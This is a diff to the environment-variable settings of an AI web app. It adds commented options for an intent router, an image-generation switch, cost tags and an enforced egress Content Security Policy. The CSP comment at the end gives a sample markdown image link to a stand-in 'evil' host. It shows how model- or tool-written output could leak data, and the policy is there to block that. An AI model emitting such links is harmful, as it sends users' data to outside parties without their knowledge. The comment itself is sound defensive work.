@@ -50,6 +50,12 @@ env:
     value: 'ai-prism'
   - name: PORT
     value: '8000'
+  # Intent router (docs/operations.md §6.18). Unset = `race` (OpenJev decides the confident turns,
+  # Haiku the rest). To go back to the Haiku classifier alone, uncomment and redeploy the SAME build;
+  # `shadow` keeps Haiku deciding and only logs OpenJev. A workspace without the OpenJev endpoint
+  # (HTTP 404) falls back to Haiku on its own with one log line; INTENT_OPENJEV_ENDPOINT changes it.
+  # - name: INTENT_ROUTER
+  #   value: 'haiku'
   - name: PGPORT
     value: '5432'
   # Time zone (IANA) where the taxímetro's billing month rolls over, e.g.
@@ -84,11 +90,22 @@ env:
     value: 'default'
   - name: IMAGE_VOLUME_NAME
     value: 'ai_prism_images'
+  # IMAGE_GENERATION=off (literal exato) desliga a geração de imagem: sem a tool generate_image e
+  # GET /api/image-models vazio. Ver docs/operations.md §6.17.
+  # - name: IMAGE_GENERATION
+  #   value: 'off'
   # Tags de recurso (JSON), gravado pelo deploy (deploy.sh / deploy.ps1 / o
   # notebook instalador) a partir de --tag/TAGS, sempre com a tag embutida
   # ai_prism_app. Lido em runtime por server/resourceTags.js (usage_context do AI
   # Gateway e query_tags do SQL Warehouse) — ver docs/tags.md. Sem deploy por
   # wrapper, fica o padrão abaixo (só a tag embutida).
+  # Optional: a distinct cost-tag value per installation (preview vs live), default =
+  # the app name. Also AI_PRISM_LAKEBASE_INSTANCE_ID to attribute untagged Lakebase
+  # compute by instance id (Provisioned), or AI_PRISM_LAKEBASE_PROJECT_ID +
+  # AI_PRISM_LAKEBASE_BRANCH_ID (project and branch UIDs, Autoscaling; otherwise resolved at
+  # runtime from PG_ENDPOINT). See docs/tags.md.
+  # - name: AI_PRISM_COST_TAG
+  #   value: 'ai-prism-preview'
   - name: AI_PRISM_RESOURCE_TAGS
     value: '{"ai_prism_app": "ai-prism"}'
   # Admin audit hash key (W2-17, docs/security-threat-model.md G8). With it, the
@@ -150,3 +167,15 @@ env:
   #   value: '600000'
   # - name: AGENT_SCHEDULER_MAX_SLEEP_MS    # the longest the scheduler sleeps between checks (default 900000)
   #   value: '900000'
+
+  # Egress CSP (md-exfil, D42). ENFORCED by default: the browser loads images, fonts, styles, media, fetches and frames only
+  # from the app itself (plus data:/blob:), so model- or tool-written `![x](https://evil/?d=...)` can not send data out with no
+  # click. A design system that pulls remote fonts or images is fixed WITHOUT a redeploy by an admin (Settings > Admin >
+  # External asset origins, live within 15 s); only add origins the organization controls, never shared hosting, form or
+  # script services (anything an allowed origin receives in a URL is readable by its owner).
+  # - name: EXTERNAL_ASSET_ORIGINS          # optional floor, space- or comma-separated https origins (no wildcard, IP, path)
+  #   value: 'https://fonts.example.com https://cdn.example.org'
+  # CSP_EGRESS=report is the emergency way back (deploy-time, never a click): the egress directives leave the enforced
+  # header and only the Report-Only policy watches. Redeploy the SAME build. Anything but "report" means enforce.
+  # - name: CSP_EGRESS
+  #   value: 'report'
